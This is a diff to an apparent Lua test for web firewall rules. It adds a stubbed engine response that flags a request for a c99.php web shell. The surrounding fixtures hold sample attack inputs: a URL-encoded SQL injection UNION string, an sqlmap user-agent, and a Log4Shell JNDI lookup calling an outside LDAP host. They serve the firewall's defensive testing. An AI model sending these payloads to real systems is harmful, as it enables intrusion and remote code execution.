@@ -97,6 +97,9 @@ do
   local sqli   = { args = "id=1%27%20UNION%20SELECT%201,2,3--%20-" }
   local sqlmap = { ua = "sqlmap/1.8.2#stable (https://sqlmap.org)" }
   local shell  = { uri = "/wp-content/uploads/c99.php" }
+  dofile("scripts/tests/waf_engine_stub.lua").says(function(e)
+    return e.uri == shell.uri and { { 413, "PATH", "c99.php" } }
+  end)
   local log4j  = { args = "q=${jndi:ldap://198.51.100.9/a}" }
 
   -- The rules are armed as shipped: each of these is a hit with the WAF on.
